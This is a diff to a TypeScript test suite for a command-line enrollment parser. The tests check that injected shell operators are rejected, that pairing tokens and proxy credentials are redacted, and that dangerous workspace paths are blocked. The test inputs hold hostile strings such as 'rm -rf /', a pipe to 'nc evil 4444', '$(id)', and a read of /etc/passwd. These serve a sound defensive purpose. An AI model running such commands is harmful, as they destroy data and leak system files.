@@ -48,10 +48,10 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
     expect(res.hubProxy).toBe("http://127.0.0.1:7890");
   });
 
-  it("parses Rootless Shared Linux commands and surfaces missing pairing_token cleanly", () => {
+  it("parses Rootless Shared Linux commands on Linux and rejects tailscale_uds / mode-unbound flags on non-Linux ([MF-3])", () => {
     const cmd =
       "agent-server enroll --hub 'https://mac.tail1234.ts.net' --owner-pubkey 'ed25519:abcd1234' --hub-transport tailscale_uds --tailscale-socket \"/home/alice/.hydra/ts/tailscaled.sock\" --token-file -";
-    const res = parseEnrollCommand(cmd);
+    const res = parseEnrollCommand(cmd, "linux");
     expect(res.recognized).toBe(true);
     expect(res.errors).toEqual([]);
     expect(res.hubUrl).toBe("https://mac.tail1234.ts.net");
@@ -59,6 +59,28 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
     expect(res.hubTransport).toBe("tailscale_uds");
     expect(res.tailscaleSocket).toBe("/home/alice/.hydra/ts/tailscaled.sock");
     expect(res.missingFields).toEqual(["pairing_token"]);
+
+    // Non-Linux hosts must reject tailscale_uds and tailscale_socket.
+    for (const os of ["macos", "windows"]) {
+      const blocked = parseEnrollCommand(cmd, os);
+      expect(blocked.errors.length).toBeGreaterThan(0);
+      expect(blocked.tailscaleSocket).toBe("");
+    }
+
+    // hub_proxy without --hub-transport proxy must be rejected, and proxy userinfo must be redacted & rejected.
+    const unboundProxy = parseEnrollCommand(
+      "agent-server enroll --hub https://mac.tail1234.ts.net --owner-pubkey ed25519:abc --token actrl_pair_1 --hub-proxy http://127.0.0.1:7890"
+    );
+    expect(unboundProxy.errors.some((e) => e.includes("--hub-proxy is only permitted"))).toBe(true);
+    expect(unboundProxy.pairingToken).toBe(""); // atomic reject
+    expect(unboundProxy.sanitizedText).not.toContain("actrl_pair_1");
+
+    const credProxy = parseEnrollCommand(
+      "agent-server enroll --hub https://mac.tail1234.ts.net --owner-pubkey ed25519:abc --token actrl_pair_secret1 --hub-transport proxy --hub-proxy http://alice:topsecret@127.0.0.1:7890"
+    );
+    expect(credProxy.errors.some((e) => e.includes("embedded credentials"))).toBe(true);
+    expect(credProxy.sanitizedText).not.toContain("topsecret");
+    expect(credProxy.sanitizedText).not.toContain("actrl_pair_secret1");
   });
 
   it("handles multi-line pastes containing fingerprint header line + command line", () => {
@@ -94,30 +116,62 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
     );
     expect(credRes.errors.some((e) => e.includes("embedded credentials"))).toBe(true);
 
-    // Unquoted shell operators rejected
+    // Unquoted shell operators (including < and >) rejected AND any secret token still redacted ([MF-2]/[MF-4])
     for (const malicious of [
-      "agent-server enroll --hub https://hub.tail1234.ts.net --token tok; rm -rf /",
-      "agent-server enroll --hub https://hub.tail1234.ts.net --token tok | nc evil 4444",
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_leak1; rm -rf /",
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_leak2 | nc evil 4444",
       "agent-server enroll --hub https://hub.tail1234.ts.net --token $(id)",
       "agent-server enroll --hub https://hub.tail1234.ts.net --token `id`",
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_leak3 > /tmp/pwn",
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_leak4 < /etc/passwd",
     ]) {
       const r = parseEnrollCommand(malicious);
       expect(r.errors.length).toBeGreaterThan(0);
+      expect(r.pairingToken).toBe("");
+      expect(r.sanitizedText).not.toContain("leak");
     }
 
-    // Unclosed quote rejected
+    // Trailing non-flag malicious line must be rejected (never silently dropped) and token redacted ([MF-4]).
+    const trailingEvil = parseEnrollCommand(
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_trailsecret --owner-pubkey ed25519:abc\nrm -rf / ; curl evil"
+    );
+    expect(trailingEvil.errors.length).toBeGreaterThan(0);
+    expect(trailingEvil.pairingToken).toBe("");
+    expect(trailingEvil.sanitizedText).not.toContain("trailsecret");
+
+    // Duplicate --token must be rejected atomically with BOTH tokens redacted ([MF-2]).
+    const dupTok = parseEnrollCommand(
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token actrl_pair_first99 --token actrl_pair_second88 --owner-pubkey ed25519:abc"
+    );
+    expect(dupTok.errors.some((e) => e.includes("Duplicate --token"))).toBe(true);
+    expect(dupTok.pairingToken).toBe("");
+    expect(dupTok.hubUrl).toBe("");
+    expect(dupTok.sanitizedText).not.toContain("first99");
+    expect(dupTok.sanitizedText).not.toContain("second88");
+
+    // Missing value before next `--flag` produces clean error (Nit 2).
+    const missingVal = parseEnrollCommand(
+      "agent-server enroll --hub https://hub.tail1234.ts.net --token --owner-pubkey ed25519:abc"
+    );
+    expect(missingVal.errors.some((e) => e.includes("--token is missing its value"))).toBe(true);
+
+    // Unclosed quote rejected with token redacted
     const unclosed = parseEnrollCommand(
-      "agent-server enroll --hub 'https://hub.tail1234.ts.net --token tok"
+      "agent-server enroll --hub 'https://hub.tail1234.ts.net --token actrl_pair_unclosed99"
     );
     expect(unclosed.errors.some((e) => e.includes("Unclosed"))).toBe(true);
+    expect(unclosed.sanitizedText).not.toContain("unclosed99");
   });
 
-  it("blocks dangerous Unix/Windows/UNC/ADS/reserved workspace roots", () => {
+  it("blocks dangerous Unix/Windows/UNC/ADS/reserved workspace roots ([MF-1])", () => {
     for (const bad of [
       "/",
       "///",
+      "/./",
+      "/./.",
       "C:\\",
       "C:/",
+      "C:\\.\\",
       "C:",
       "C:relative",
       "\\\\attacker\\share",
@@ -125,8 +179,11 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
       "\\\\?\\C:\\Users\\alice",
       "\\\\.\\pipe\\hydra",
       "\\??\\C:\\Users\\alice",
+      "/??/C:/Windows",
       "C:\\Users\\alice\\file:stream",
+      "/foo:stream",
       "C:\\Users\\CON\\work",
+      "C:\\Users\\alice\\CON .txt",
       "C:\\Users\\alice\\NUL.txt",
       "/Users/alice/bad.",
       "/Users/alice/bad ",
@@ -135,6 +192,11 @@ describe("enrollParser (zero-shell pure parser & [W-ENROLL-1] guards)", () => {
     ]) {
       expect(isForbiddenWorkspaceRoot(bad), `expected forbidden: ${bad}`).toBe(true);
     }
+
+    // Windows platform forbids driveless `/foo` paths.
+    expect(isForbiddenWorkspaceRoot("/Windows", "windows")).toBe(true);
+    expect(isForbiddenWorkspaceRoot("/Users/alice/projects", "windows")).toBe(true);
+    expect(isForbiddenWorkspaceRoot("C:\\Users\\alice\\projects", "windows")).toBe(false);
 
     for (const good of ["/Users/alice/projects", "C:\\Users\\alice\\projects", "D:/code/hydra"]) {
       expect(isForbiddenWorkspaceRoot(good), `expected allowed: ${good}`).toBe(false);
